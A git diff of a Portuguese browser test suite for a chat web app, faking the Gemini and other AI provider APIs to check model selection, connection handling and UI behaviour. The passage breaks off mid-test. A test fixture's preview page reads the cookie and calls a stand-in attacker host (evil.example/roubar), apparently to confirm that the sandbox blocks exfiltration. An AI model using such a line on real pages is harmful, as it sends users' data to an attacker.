@@ -45,7 +45,7 @@ const COLETOR = 'window.__erros = []; addEventListener("error", (e) => __erros.p
 // o Gemini de mentira: a lista de modelos e as respostas da fila (__respostas), em pedaços (um por leitura). A fila vive
 // no sessionStorage da aba: ela passa de uma página para a outra, como a conversa.
 const GEMINI_FALSO = `
-window.__pedidos = []; window.__melhoras = []; window.__daPrevia = null;
+window.__pedidos = []; window.__conexoes = []; window.__melhoras = []; window.__daPrevia = null;
 const fila = (nome) => ({
   ler() { try { return JSON.parse(sessionStorage.getItem(nome) || '[]'); } catch { return []; } },
   tirar() { const f = this.ler(); const r = f.shift(); sessionStorage.setItem(nome, JSON.stringify(f)); return r; },
@@ -57,7 +57,9 @@ window.fetch = async (url, init = {}) => {
   const u = String(url);
   if (!u.startsWith('https://generativelanguage.googleapis.com/')) return fetchDeVerdade(url, init);
   const chave = new Headers(init.headers || {}).get('x-goog-api-key');
-  window.__pedidos.push({ url: u, chave, corpo: init.body ? JSON.parse(init.body) : null });
+  // v0.107.0: quem começa a escrever já abre a conexão (sem chave e sem texto): não é um pedido à IA
+  if (init.method === 'HEAD') { window.__conexoes.push({ url: u, chave, corpo: init.body || null }); return new Response(null, { status: 404 }); }
+  window.__pedidos.push({ url: u, chave, corpo: init.body ? JSON.parse(init.body) : null, cache: init.cache || '' });
   const json = (status, o) => new Response(JSON.stringify(o), { status, headers: { 'content-type': 'application/json' } });
   if (u.includes('/models?')) {
     if (chave === ${JSON.stringify(CHAVE_RUIM)}) return json(400, { error: { code: 400, message: 'API key not valid. Please pass a valid API key.' } });
@@ -127,7 +129,7 @@ window.fetch = async (url, init = {}) => {
     // um pedaço é um texto ou, v0.96.0, { partes } (uma chamada de ferramenta, como o Gemini manda: inteira, num pedaço)
     if (i < r.sse.length) { const x = r.sse[i++]; c.enqueue(ev({ candidates: [{ content: { parts: typeof x === 'string' ? [{ text: x }] : x.partes } }] })); return; }
     if (r.cortar) { c.error(new TypeError('network error')); return; }
-    c.enqueue(ev({ candidates: [{ content: { parts: [] }, finishReason: r.fim || 'STOP', ...(r.ground ? { groundingMetadata: r.ground } : {}) }] })); c.close();
+    c.enqueue(ev({ candidates: [{ content: { parts: [] }, finishReason: r.fim || 'STOP', ...(r.ground ? { groundingMetadata: r.ground } : {}) }], ...(r.uso ? { usageMetadata: r.uso } : {}) })); c.close();
   } }), { status: 200, headers: { 'content-type': 'text/event-stream' } });
 };
 window.__falas = []; if (window.speechSynthesis) { speechSynthesis.speak = (u) => { __falas.push(u.text); }; speechSynthesis.cancel = () => {}; }
@@ -139,11 +141,21 @@ const SITE = '```html\n<!doctype html><html><head><style>h1{color:#b45309}</styl
   + 'fetch("https://evil.example/roubar").then(() => "saiu", () => "bloqueada").then((rede) => parent.postMessage({ daPrevia: true, h1: document.querySelector("h1").textContent, arm, cookie, rede }, "*"));'
   + '</script></body></html>\n```';
 
+// v0.109.0: a janela "Quem responde" lê o catálogo público de todas as IAs: nos testes, o de mentira, e nada sai para a
+// internet (com rede, como no GitHub, vinha o de verdade, e o resultado dependia de ele chegar a tempo)
+const CATALOGO_FALSO = `
+{
+  const antes = window.fetch;
+  window.fetch = async (url, init) => String(url && url.url ? url.url : url).startsWith('https://openrouter.ai/api/v1/models')
+    ? new Response(${JSON.stringify(JSON.stringify(require('./fixtures/catalogo-das-ias.json')))}, { status: 200, headers: { 'content-type': 'application/json' } })
+    : antes(url, init);
+}
+`;
 async function abrir(url, { largura = 1280, altura = 900, celular = false } = {}) {
   const nav = new Navegador({ executavel: CHROME, permitirLocal: true, navegacaoBarrada: () => null });
   await nav.iniciar();
   await nav.enviar('Emulation.setDeviceMetricsOverride', { width: largura, height: altura, deviceScaleFactor: 1, mobile: celular });
-  await nav.enviar('Page.addScriptToEvaluateOnNewDocument', { source: COLETOR + GEMINI_FALSO });
+  await nav.enviar('Page.addScriptToEvaluateOnNewDocument', { source: `${COLETOR}${GEMINI_FALSO}\n${CATALOGO_FALSO}` });
   await nav.abrir(url);
   return nav;
 }
@@ -208,7 +220,7 @@ async function servir(t) {
 async function guardarChave(nav, base) {
   if (await js(nav, 'location.pathname') !== '/web') await ir(nav, `${base}/web#chave`);
   await js(nav, 'document.querySelector(".aba[data-aba=chave]").click()');
-  await js(nav, `document.getElementById('chave').value = ${JSON.stringify(CHAVE)}`);
+  await js(nav, `document.getElementById('chave-nova').value = ${JSON.stringify(CHAVE)}`);
   await clicar(nav, 'btn-guardar-chave');
   await esperar(nav, '/guardada e conferida com o Google/.test(document.getElementById("status").textContent)');
 }
@@ -248,6 +260,8 @@ test('Gemini Code Web no navegador: o chat é a página principal — a chave pe
   await fila(nav, { status: 503, corpo: { error: { message: 'The model is overloaded.' } } },
     { sse: ['Claro! Aqui vai ', 'a lista:\n\n- um', ' item'], cortar: true },
     { sse: ['\n- outro item\n\nE não, você não é um id', 'iota.'] });
+  await js(nav, "(() => { const t = document.getElementById('texto'); t.value = 'me dá'; t.dispatchEvent(new Event('input', { bubbles: true })); })()");
+  await esperar(nav, 'window.__conexoes.length === 1');
   await enviar(nav, 'me dá uma lista de coisas');
   assert.equal((await respostas(nav)).at(-1), 'Claro! Aqui vai a lista:\n\num item\noutro item\n\nE não, você não é um i*****.');
   let ps = await streams(nav);
@@ -258,10 +272,10 @@ test('Gemini Code Web no navegador: o chat é a página principal — a chave pe
   assert.deepEqual(ps[0].corpo.safetySettings, Seg.configDeSeguranca('padrao'));
   assert.ok(ps[0].corpo.systemInstruction.parts[0].text.includes(Seg.REGRAS), 'as regras de conduta vão junto');
   assert.equal(ps[0].corpo.generationConfig, undefined, 'no normal, o modelo decide quanto pensa');
-  // v0.105.0: o tempo medido embaixo da resposta, e a conexão com o Gemini aberta enquanto a pessoa escrevia
+  // v0.105.0: o tempo medido embaixo da resposta, e a conexão com o Gemini aberta enquanto a pessoa escreve (v0.107.0: um
+  // HEAD sem a chave e sem o texto, que também traz a permissão do Google; o "preconnect" não abria conexão nenhuma)
   assert.match(await js(nav, '[...document.querySelectorAll(".msg-agente .tempo-msg")].at(-1).textContent'), /^1ª palavra em \d+,\d s · pronta em \d+,\d s$/);
-  await js(nav, "document.getElementById('texto').dispatchEvent(new Event('input', { bubbles: true }))");
-  assert.deepEqual(await js(nav, '[...document.querySelectorAll("link[rel=preconnect][data-preconexao]")].map((l) => [l.href, l.crossOrigin])'), [['https://generativelanguage.googleapis.com/', 'anonymous']]);
+  assert.deepEqual(await js(nav, 'window.__conexoes.map((c) => [new URL(c.url).origin, c.chave, c.corpo])'), [['https://generativelanguage.googleapis.com', '', null]]);
   // v0.105.0: a regra da escrita vai junto; "Corrigir a escrita" devolve o texto corrigido para a caixa (nada é enviado)
   // e "Desfazer" traz o de antes
   const MelEsc = require('../src/site/publico/melhorar-nucleo');
@@ -278,8 +292,8 @@ test('Gemini Code Web no navegador: o chat é a página principal — a chave pe
   assert.ok(daCorrecao[0].url.endsWith(':generateContent') && daCorrecao[0].chave === CHAVE && !daCorrecao[0].url.includes(CHAVE));
   assert.equal(daCorrecao[0].corpo.systemInstruction.parts[0].text, MelEsc.INSTRUCAO_CORRIGIR);
   assert.equal(daCorrecao[0].corpo.contents[0].parts[0].text, '⟦ola tudo bem⟧');
-  assert.equal(await js(nav, 'document.getElementById("btn-desfazer-correcao").hidden'), false);
-  await clicar(nav, 'btn-desfazer-correcao');
+  assert.match(await texto(nav, 'escrita-faixa'), /^Corrigi \d+ pontos/, 'e mostra o que mudou');
+  await js(nav, 'document.querySelector("#escrita-faixa .escrita-botao").click()');
   assert.equal(await js(nav, 'document.getElementById("texto").value'), 'ola tudo bem');
   assert.equal((await respostas(nav)).length, falasAntes, 'nada foi enviado à conversa');
   await js(nav, "(() => { const t = document.getElementById('texto'); t.value = ''; t.dispatchEvent(new Event('input', { bubbles: true })); })()");
@@ -334,8 +348,11 @@ test('Gemini Code Web no navegador: o chat é a página principal — a chave pe
   // v0.99.0: as figurinhas do Tuim — a instrução vai junto e a marca vira desenho (um id inventado fica escrito)
   const Bic = require('../src/site/publico/bichinho-nucleo');
   assert.ok(ps[0].corpo.systemInstruction.parts[0].text.includes(Bic.INSTRUCAO_FIGURINHAS), 'a instrução das figurinhas vai junto');
+  const antesDoSimples = (await pedidos(nav)).length;
   await fila(nav, { sse: ['Boa! [figurinha:parabens] [figurinha:naoexiste]'] });
   await enviar(nav, 'consegui!');
+  // v0.107.0: um pedido simples pensa pouco (a primeira palavra chega antes); nos outros, o modelo decide
+  assert.deepEqual((await streams(nav, antesDoSimples))[0].corpo.generationConfig, { thinkingConfig: { thinkingLevel: 'low' } }, 'um pedido simples pensa pouco');
   await esperar(nav, 'document.querySelector(".msg-agente .figurinha svg.tuim-svg")');
   assert.equal(await js(nav, 'document.querySelector(".msg-agente .figurinha").getAttribute("aria-label")'), `Figurinha: ${Bic.FIGURINHAS.parabens.nome}`);
   assert.ok((await respostas(nav)).at(-1).includes('[figurinha:naoexiste]'), 'id que não existe fica escrito');
@@ -432,7 +449,7 @@ test('Gemini Code Web no navegador: o chat é a página principal — a chave pe
 
   // 6) ajustes: os modelos da chave na lista; a segurança "família" e o modo contínuo de volta valem no chat
   await js(nav, 'document.querySelector(".aba[data-aba=ajustes]").click()');
-  assert.deepEqual(await js(nav, '[...document.querySelectorAll("#modelo-ultra option")].map((o) => o.textContent)'), ['Automático (gemini-3.6-pro)', 'gemini-3.6-flash', 'gemini-3.6-pro']);
+  assert.deepEqual(await js(nav, '[...document.querySelectorAll("#modelo-ultra option")].map((o) => `${o.value}=${o.textContent}`)'), ['=Automático (Gemini 3.6 Pro)', 'gemini-3.6-pro=Gemini 3.6 Pro', 'gemini-3.6-flash=Gemini 3.6 Flash']);
   await js(nav, 'document.querySelector("input[name=seguranca][value=familia]").click()');
   await clicar(nav, 'continuo');
   assert.match(await texto(nav, 'status'), /Modo contínuo: ligado/);
@@ -455,36 +472,173 @@ test('Gemini Code Web no navegador: o chat é a página principal — a chave pe
   assert.deepEqual(await js(nav, 'window.__erros'), []);
 });
 
-test('v0.108.1: o topo do chat é o de antes; quem responde e o tamanho da resposta funcionam pelo menu, e o modo não desliga o Ultra', { skip: pular, timeout: 120000 }, async (t) => {
-  const Modos = require('../src/site/publico/modos-nucleo');
+test('v0.109.0: o topo do app 0.107.0 no site — quem responde e o tamanho funcionam no topo, e o modo não desliga o Ultra', { skip: pular, timeout: 120000 }, async (t) => {
   const base = await servir(t);
   const nav = await abrir(`${base}/web#chave`, { largura: 412, altura: 892, celular: true });
   t.after(() => nav.fechar());
   await esperar(nav, 'document.readyState === "complete"');
   await guardarChave(nav, base);
   await ir(nav, `${base}/chat`);
-  await esperar(nav, 'document.getElementById("sel-ia").options.length === 1');
-  assert.ok(await js(nav, 'document.querySelector(".logo").offsetWidth > 0'), 'o logo aparece no celular');
-  const setModo = (v) => js(nav, `(() => { const s = document.getElementById('sel-modo'); s.value = ${JSON.stringify(v)}; s.dispatchEvent(new Event('change', { bubbles: true })); })()`);
-  // v0.108.1: o topo de antes (só o modo; a IA única não aparece lá); quem responde e o tamanho da resposta no menu
-  assert.ok(await js(nav, 'document.getElementById("ia-caixa").hidden'), 'com uma IA só, nada dela no topo');
-  await js(nav, "document.getElementById('menu-funcoes').open = true");
-  assert.equal(await texto(nav, 'ia-picker-nome'), 'Gemini');
-  await clicar(nav, 'btn-ia-picker');
-  assert.deepEqual(await js(nav, "[document.getElementById('ia-picker').open, document.querySelector('.ia-picker-conta').textContent, ...[...document.querySelectorAll('.ia-picker-opcao')].map((b) => b.textContent)]"), [true, '1 IA disponível', 'Gemini']);
-  await js(nav, "document.querySelector('.ia-picker-opcao').click()");
-  assert.equal(await js(nav, "document.getElementById('ia-picker').open"), false, 'escolher fecha a janela');
-  const setTamanho = (v) => js(nav, `(() => { const s = document.getElementById('sel-resposta'); s.value = ${JSON.stringify(v)}; s.dispatchEvent(new Event('change', { bubbles: true })); })()`);
+  await esperar(nav, 'document.getElementById("quem-nome").textContent.startsWith("Gemini ")');
+  // as três escolhas numa linha só, sem passar da tela
+  const topo = await js(nav, `['sel-modo', 'btn-quem', 'sel-resposta'].map((id) => { const r = document.getElementById(id).getBoundingClientRect(); return [Math.round(r.top + r.height / 2), r.width > 0 && r.left >= 0 && r.right <= innerWidth]; })`);
+  assert.deepEqual(topo.map((x) => x[1]), [true, true, true]);
+  assert.ok(Math.max(...topo.map((x) => x[0])) - Math.min(...topo.map((x) => x[0])) <= 2, 'na mesma linha');
+  // o menu: o título "Funções" numa linha inteira, em cima da lista
+  await js(nav, `document.getElementById('menu-funcoes').open = true`);
+  assert.ok(await js(nav, `(() => { const m = document.getElementById('menu-funcoes'); return m.querySelector('summary').getBoundingClientRect().bottom <= m.querySelector('.lateral-funcoes-links').getBoundingClientRect().top + 1; })()`), 'o título em cima, não do lado');
+  const mudar = (id, v) => js(nav, `(() => { const s = document.getElementById(${JSON.stringify(id)}); s.value = ${JSON.stringify(v)}; s.dispatchEvent(new Event('change', { bubbles: true })); })()`);
   await clicar(nav, 'btn-ultra');
-  await setModo('cyber');
+  await mudar('sel-modo', 'cyber');
   assert.equal(await js(nav, 'document.getElementById("btn-ultra").getAttribute("aria-pressed")'), 'true', 'trocar o modo não desliga o Ultra');
-  await setTamanho('resumida');
-  const antesDoTamanho = (await pedidos(nav)).length;
+  await mudar('sel-resposta', 'curta');
+  await esperar(nav, '/Respostas: curta/.test(document.getElementById("status").textContent)');
+  const antes = (await pedidos(nav)).length;
   await fila(nav, { sse: ['Curto.'] });
   await enviar(nav, 'explique o que é um firewall');
-  const doTamanho = (await streams(nav, antesDoTamanho)).at(-1);
-  assert.ok(doTamanho.corpo.systemInstruction.parts[0].text.includes(Modos.TAMANHOS.resumida), 'o tamanho escolhido vai no pedido');
-  assert.equal(modelosDe([doTamanho])[0], 'gemini-3.6-pro', 'com o Ultra, o modelo mais forte');
+  const pedido = (await streams(nav, antes)).at(-1);
+  assert.match(pedido.corpo.systemInstruction.parts[0].text, /Tamanho: curta/);
+  assert.equal(modelosDe([pedido])[0], 'gemini-3.6-pro', 'com o Ultra, o modelo mais forte');
+  assert.deepEqual(await js(nav, 'window.__erros'), []);
+});
+
+// v0.109.0: as outras IAs de mentira: o catálogo público (sem chave), a lista de cada empresa e a resposta. Cada pedido fica
+// em __outras (no sessionStorage: a página troca no meio do teste)
+const IAS_FALSAS = `
+{
+  const antes = window.fetch;
+  const CATALOGO = ${JSON.stringify(require('./fixtures/catalogo-das-ias.json').data)};
+  const LISTAS = {
+    'api.anthropic.com': ['claude-opus-5-6', 'claude-sonnet-5-6'], 'api.x.ai': ['grok-4.7', 'grok-4.6', 'grok-4.5'],
+    'openrouter.ai': CATALOGO,
+  };
+  window.fetch = async (url, init = {}) => {
+    const u = new URL(String(url), location.href);
+    if (!Object.hasOwn(LISTAS, u.host)) return antes(url, init);
+    const h = new Headers(init.headers || {});
+    const chave = h.get('x-api-key') || (h.get('authorization') || '').replace(/^Bearer /, '');
+    const corpo = init.body ? JSON.parse(init.body) : null;
+    if (init.method !== 'HEAD') sessionStorage.setItem('__outras', JSON.stringify([...JSON.parse(sessionStorage.getItem('__outras') || '[]'), { host: u.host, caminho: u.pathname, comChave: Boolean(chave), modelo: corpo && corpo.model }]));
+    const json = (status, o) => new Response(JSON.stringify(o), { status, headers: { 'content-type': 'application/json' } });
+    if (init.method === 'HEAD') return new Response(null, { status: 200 });
+    if (u.pathname.endsWith('/models')) {
+      if (u.host === 'openrouter.ai') return sessionStorage.getItem('__semCatalogo') ? json(503, {}) : json(200, { data: CATALOGO });
+      return chave ? json(200, { data: LISTAS[u.host].map((id) => ({ id })) }) : json(401, {});
+    }
+    if (u.pathname.endsWith('/key')) return json(200, { data: {} });
+    const texto = 'Aqui é o ' + corpo.model + '.';
+    const linhas = u.host === 'api.anthropic.com'
+      ? [{ type: 'message_start', message: { id: 'm', type: 'message', role: 'assistant', content: [], usage: { input_tokens: 1, output_tokens: 1 } } }, { type: 'content_block_start', index: 0, content_block: { type: 'text', text: '' } },
+        { type: 'content_block_delta', index: 0, delta: { type: 'text_delta', text: texto } }, { type: 'content_block_stop', index: 0 }, { type: 'message_delta', delta: { stop_reason: 'end_turn' }, usage: { output_tokens: 5 } }, { type: 'message_stop' }].map((x) => 'event: ' + x.type + '\\ndata: ' + JSON.stringify(x) + '\\n\\n')
+      : ['data: ' + JSON.stringify({ choices: [{ index: 0, delta: { role: 'assistant', content: texto }, finish_reason: null }] }) + '\\n\\n', 'data: ' + JSON.stringify({ choices: [{ index: 0, delta: {}, finish_reason: 'stop' }] }) + '\\n\\n', 'data: [DONE]\\n\\n'];
+    return new Response(linhas.join(''), { status: 200, headers: { 'content-type': 'text/event-stream' } });
+  };
+}
+`;
+
+test('v0.109.0: "Quem responde" mostra os modelos de todas as IAs, com chave ou sem; a chave guardada já escolhe o modelo, um para o Normal e outro para o Ultra', { skip: pular, timeout: 180000 }, async (t) => {
+  // chaves FICTÍCIAS, montadas em partes
+  const parte = 'chaveficticiadeteste0123456789';
+  const CHAVES = { claude: ['sk', 'ant', 'api03', parte].join('-'), xai: ['xai', parte].join('-') };
+  const base = await servir(t);
+  const nav = await abrir(`${base}/web#chave`, { largura: 412, altura: 892, celular: true });
+  t.after(() => nav.fechar());
+  await nav.enviar('Page.addScriptToEvaluateOnNewDocument', { source: IAS_FALSAS });
+  await esperar(nav, 'document.readyState === "complete"');
+  await guardarChave(nav, base);
+  await ir(nav, `${base}/chat`);
+  await esperar(nav, 'document.getElementById("quem-nome").textContent.startsWith("Gemini ")');
+  const outras = () => js(nav, `JSON.parse(sessionStorage.getItem('__outras') || '[]')`);
+  const abrirJanela = async () => { await clicar(nav, 'btn-quem'); await esperar(nav, `[...document.querySelectorAll('.qr-ia')].some((h) => h.textContent.startsWith('OpenRouter'))`); };
+  const secoes = () => js(nav, `[...document.querySelectorAll('.qr-secao')].filter((s) => !s.hidden).map((s) => s.querySelector('.qr-ia').textContent)`);
+  const item = (valor) => `document.querySelector(${JSON.stringify(`.qr-item[data-valor="${valor}"]`)})`;
+  assert.deepEqual(await outras(), [], 'nada vai às outras IAs antes de a janela abrir');
+
+  // sem nenhuma chave das outras: todas elas aparecem, com os modelos e o aviso da chave
+  await abrirJanela();
+  const s = await secoes();
+  assert.match(s[0], /^Gemini \d+ modelos$/);
+  for (const nome of ['Claude', 'GPT', 'Grok', 'DeepSeek', 'Mistral', 'Meta', 'Qwen', 'GLM', 'MiniMax']) assert.ok(s.some((x) => new RegExp(`^${nome} \\d+ modelos? · sem chave ainda$`).test(x)), `${nome}: ${s.join(' | ')}`);
+  assert.match(await js(nav, `document.querySelector('.qr-conta').textContent`), /^\d+ modelos: \d+ prontos, \d+ pedem a chave$/);
+  assert.match(await js(nav, `${item('claude:claude-opus-5.6')}.textContent`), /^Claude Opus 5\.6 mais forte precisa da chave/);
+  assert.ok(!(await js(nav, `document.querySelector('.qr-rolo').textContent`)).includes('(batch)'), 'o preço de lote não conversa');
+  assert.deepEqual((await outras()).map((p) => [p.host, p.caminho, p.comChave]), [['openrouter.ai', '/api/v1/models', false]], 'só o catálogo público, sem chave nenhuma');
+  assert.equal(await js(nav, 'document.documentElement.scrollWidth <= innerWidth && document.querySelector(".qr").scrollWidth <= innerWidth'), true);
+  // os de cada empresa aparecem todos
+  const quantos = (nome) => js(nav, `(() => { const s = [...document.querySelectorAll('.qr-secao')].find((x) => x.querySelector('.qr-ia').textContent.startsWith(${JSON.stringify(nome)})); return [s.querySelectorAll('.qr-item').length, parseInt(s.querySelector('.qr-quantos').textContent, 10), Boolean(s.querySelector('.qr-ver'))]; })()`);
+  const [claudes, contados, temVer] = await quantos('Claude');
+  assert.ok(claudes > 10 && claudes === contados && !temVer, `${claudes} de ${contados}`);
+  // os atalhos levam até a IA; a busca acha em todas
+  await js(nav, `[...document.querySelectorAll('.qr-atalho')].find((b) => b.textContent === 'Grok').click()`);
+  await esperar(nav, `(() => { const r = document.querySelector('.qr-rolo').getBoundingClientRect(); const g = ${item('xai:grok-4.7')}.getBoundingClientRect(); return g.top >= r.top && g.bottom <= r.bottom; })()`);
+  await js(nav, `{ const c = document.querySelector('.qr-campo'); c.value = 'sonnet'; c.dispatchEvent(new Event('input')); }`);
+  assert.deepEqual((await secoes()).map((x) => x.split(' ')[0]), ['Claude'], 'e nenhum aparece duas vezes');
+  await js(nav, `{ const c = document.querySelector('.qr-campo'); c.value = ''; c.dispatchEvent(new Event('input')); }`);
+
+  // tocar num modelo lá embaixo: ele fica onde estava, com o aviso do que falta inteiro na tela (a lista pulava)
+  const noQuadro = () => js(nav, 'new Promise((r) => requestAnimationFrame(() => requestAnimationFrame(() => setTimeout(r, 50))))');
+  for (const [nome, valor] of [['Claude', 'claude:claude-opus-5.6'], ['Grok', 'xai:grok-4.7']]) {
+    await js(nav, `[...document.querySelectorAll('.qr-atalho')].find((b) => b.textContent === '${nome}').click()`);
+    await noQuadro();
+    const antes = await js(nav, `Math.round(${item(valor)}.getBoundingClientRect().top)`);
+    await js(nav, `${item(valor)}.click()`);
+    await noQuadro();
+    const [topo, inteiro] = await js(nav, `(() => { const r = document.querySelector('.qr-rolo').getBoundingClientRect(); const f = document.querySelector('.qr-falta').getBoundingClientRect(); return [Math.round(${item(valor)}.getBoundingClientRect().top), f.top >= r.top && f.bottom <= r.bottom + 1]; })()`);
+    assert.ok(inteiro && Math.abs(topo - antes) <= 12, `${nome}: estava em ${antes}, foi para ${topo}; aviso inteiro na tela: ${inteiro}`);
+  }
+  await js(nav, `${item('xai:grok-4.7')}.click()`);
+  assert.equal(await js(nav, `Boolean(document.querySelector('.qr-falta'))`), false, 'outro toque fecha o aviso');
+
+  // no Ultra, tocar no Claude diz o que falta e leva para a página Chaves, já nele; guardar a chave escolhe o modelo
+  const comAChave = async (modo, valor, ia, nomeDaIa, nomeDoModelo) => {
+    await js(nav, `document.getElementById('qr-aba-${modo}').click()`);
+    const antes = await js(nav, `document.querySelector('.qr-aba[aria-selected=true] .qr-aba-quem').textContent`);
+    await js(nav, `${item(valor)}.click()`);
+    assert.match(await js(nav, `document.querySelector('.qr-falta').textContent`), new RegExp(`^Para o ${nomeDoModelo.replace('.', '\\.')} responder${modo === 'ultra' ? ' no Ultra' : ''}, falta a chave do ${nomeDaIa}\\. Pegue em `));
+    assert.equal(await js(nav, `document.querySelector('.qr-aba[aria-selected=true] .qr-aba-quem').textContent`), antes, 'sem a chave, nada muda');
+    await js(nav, `document.querySelector('.qr-falta .qr-forte').click()`);
+    await esperar(nav, `location.pathname === '/chaves' && /^Cole a chave do/.test(document.getElementById('ias-msg').textContent)`);
+    assert.equal(await js(nav, `document.getElementById('ias-qual').value`), ia);
+    await js(nav, `document.getElementById('ias-chave').value = ${JSON.stringify(CHAVES[ia])}; document.getElementById('form-ias').requestSubmit()`);
+    await esperar(nav, `/já pode voltar para o chat/.test(document.getElementById('ias-msg').textContent)`);
+    assert.ok((await texto(nav, 'ias-msg')).endsWith(`Agora o ${nomeDoModelo} responde no ${modo === 'ultra' ? 'Ultra' : 'Normal'}: já pode voltar para o chat.`));
+    await ir(nav, `${base}/chat`);
+  };
+  await comAChave('ultra', 'claude:claude-opus-5.6', 'claude', 'Claude', 'Claude Opus 5.6');
+  await esperar(nav, 'document.getElementById("quem-nome").textContent.startsWith("Gemini ")'); // o Normal continua no Gemini
+  await abrirJanela();
+  assert.ok((await secoes()).some((x) => /^Claude \d+ modelos$/.test(x)), 'com a chave, a lista é a da empresa');
+  await comAChave('normal', 'xai:grok-4.7', 'xai', 'Grok', 'Grok 4.7');
+  await esperar(nav, 'document.getElementById("quem-nome").textContent === "Grok 4.7"');
+
+  // cada modo responde com o modelo escolhido para ele
+  const conversas = async () => (await outras()).filter((p) => p.modelo).map((p) => [p.host, p.modelo]);
+  await enviar(nav, 'oi, tudo bem?');
+  assert.equal((await respostas(nav)).at(-1), 'Aqui é o grok-4.7.');
+  await clicar(nav, 'btn-ultra');
+  assert.equal(await texto(nav, 'quem-nome'), 'Claude Opus 5.6');
+  await enviar(nav, 'e agora?');
+  assert.equal((await respostas(nav)).at(-1), 'Aqui é o claude-opus-5-6.');
+  assert.deepEqual(await conversas(), [['api.x.ai', 'grok-4.7'], ['api.anthropic.com', 'claude-opus-5-6']]);
+  // o catálogo foi lido uma vez só (fica cifrado neste navegador) e não leva nada da pessoa
+  assert.equal((await outras()).filter((p) => p.host === 'openrouter.ai').length, 1);
+  assert.deepEqual(await js(nav, 'window.__erros'), []);
+});
+
+test('v0.109.0: sem o catálogo público, a janela diz o que houve e as IAs com chave continuam funcionando', { skip: pular, timeout: 120000 }, async (t) => {
+  const base = await servir(t);
+  const nav = await abrir(`${base}/web#chave`, { largura: 412, altura: 892, celular: true });
+  t.after(() => nav.fechar());
+  await nav.enviar('Page.addScriptToEvaluateOnNewDocument', { source: `sessionStorage.setItem('__semCatalogo', '1');\n${IAS_FALSAS.replace("'openrouter.ai': CATALOGO", "'openrouter.ai': CATALOGO, 'ai-gateway.vercel.sh': []").replace("u.host === 'openrouter.ai')", "['openrouter.ai', 'ai-gateway.vercel.sh'].includes(u.host))")}` });
+  await esperar(nav, 'document.readyState === "complete"');
+  await guardarChave(nav, base);
+  await ir(nav, `${base}/chat`);
+  await esperar(nav, 'document.getElementById("quem-nome").textContent.startsWith("Gemini ")');
+  await clicar(nav, 'btn-quem');
+  await esperar(nav, `/Não deu para ler os modelos das IAs sem chave.*Tentar de novo/.test(document.querySelector('.qr-rolo').textContent)`);
+  assert.match(await js(nav, `document.querySelector('.qr-conta').textContent`), /^\d+ modelos para escolher$/);
+  await js(nav, `sessionStorage.removeItem('__semCatalogo'); [...document.querySelectorAll('.qr-nota .qr-acao')].at(-1).click()`);
+  await esperar(nav, `[...document.querySelectorAll('.qr-ia')].some((h) => h.textContent.startsWith('Claude'))`);
   assert.deepEqual(await js(nav, 'window.__erros'), []);
 });
 
@@ -502,6 +656,14 @@ test('Gemini Code Web no celular: nenhuma página sai para o lado, e nenhuma abr
   for (const aba of ['site', 'chave', 'ajustes']) {
     await js(cel, `document.querySelector(".aba[data-aba=${aba}]").click()`);
     assert.ok(await js(cel, 'document.documentElement.scrollWidth <= 390'), `a aba ${aba} não sai para o lado`);
+  }
+  // aberta pelo endereço (o menu do chat, o botão do widget), cada aba começa do topo: o campo da chave à vista
+  for (const aba of ['chave', 'site', 'ajustes']) {
+    await ir(cel, `${base}/estudo`);
+    await ir(cel, `${base}/web#${aba}`);
+    await esperar(cel, `document.readyState === "complete" && document.getElementById("aba-${aba}").hidden === false`);
+    await new Promise((r) => setTimeout(r, 300));
+    assert.equal(await js(cel, 'Math.round(window.scrollY)'), 0, `a aba ${aba} pelo endereço começa do topo`);
   }
   assert.deepEqual(await js(cel, 'window.__erros'), []);
 
@@ -546,18 +708,25 @@ test('Gemini Code Web no navegador: o pedido melhorado vai junto, a conversa enc
 
   // 1) melhorar o pedido: a fala mostra o original; o melhorado fica embaixo (fechado); a IA recebe os dois
   const MELHORADO = 'Explique em 3 passos curtos como fazer café coado, com as medidas de pó e água.';
+  // (v0.107.0: só um pedido de criar passa antes pelo melhorador; a pergunta vai direto, com um pedido só)
   await js(nav, `window.__melhoras.push({ texto: ${JSON.stringify(MELHORADO)} })`);
   await fila(nav, { sse: ['Passo 1: ferva a água.'] });
-  await enviar(nav, 'como faz café coado');
-  assert.equal(await js(nav, 'document.querySelector(".msg-voce .balao").textContent'), 'como faz café coado');
+  await enviar(nav, 'escreve um guia de café coado');
+  assert.equal(await js(nav, 'document.querySelector(".msg-voce .balao").textContent'), 'escreve um guia de café coado');
   assert.equal(await js(nav, 'document.querySelector(".msg-voce details.melhorado p").textContent'), MELHORADO);
   assert.equal(await js(nav, 'document.querySelector("details.melhorado").open'), false, 'fechado: a conversa fica limpa');
   const ps = await pedidos(nav);
   const melhora = ps.find((p) => p.url.includes(':generateContent'));
   assert.ok(melhora && melhora.chave === CHAVE && !melhora.url.includes(CHAVE));
   assert.match(melhora.corpo.systemInstruction.parts[0].text, /NÃO responda o pedido/);
-  assert.equal(melhora.corpo.contents[0].parts[0].text, '⟦como faz café coado⟧');
-  assert.equal((await streams(nav)).at(-1).corpo.contents.at(-1).parts[0].text, Mel.juntar('como faz café coado', MELHORADO), 'a IA recebe o original e o melhorado');
+  assert.equal(melhora.corpo.contents[0].parts[0].text, '⟦escreve um guia de café coado⟧');
+  assert.equal((await streams(nav)).at(-1).corpo.contents.at(-1).parts[0].text, Mel.juntar('escreve um guia de café coado', MELHORADO), 'a IA recebe o original e o melhorado');
+  const antesDaPergunta = (await pedidos(nav)).length;
+  await fila(nav, { sse: ['Coado: o filtro segura o pó.'] });
+  await enviar(nav, 'como faz café coado?');
+  const daPergunta = (await pedidos(nav)).slice(antesDaPergunta);
+  assert.equal(daPergunta.length, 1, 'uma pergunta é um pedido só');
+  assert.equal(daPergunta[0].corpo.contents.at(-1).parts[0].text, 'como faz café coado?');
 
   // 2) a IA encerra a conversa (a marca vem partida em dois pedaços): a marca não aparece; a caixa trava
   await fila(nav, { sse: ['Entendo, mas não vou continuar assim. Vou encerrar esta conversa por aqui. [ENCER', 'RAR CONVERSA]'] });
@@ -2443,6 +2612,69 @@ test('Gemini Code Web no navegador (v0.102.0): vídeos no chat — o navegador t
   assert.deepEqual(await js(nav, 'window.__erros'), []);
 });
 
+test('versão web: a escrita e a resposta (v0.107.0) — a conexão abre ao escrever (sem chave nem texto), corrigir e desfazer, o tempo com os tokens, os botões de seguir e o tamanho (o mesmo dos Ajustes)', { skip: pular, timeout: 180000 }, async (t) => {
+  const base = await servir(t);
+  const nav = await abrir(`${base}/web`, { largura: 390, altura: 780, celular: true });
+  t.after(() => nav.fechar());
+  await guardarChave(nav, base);
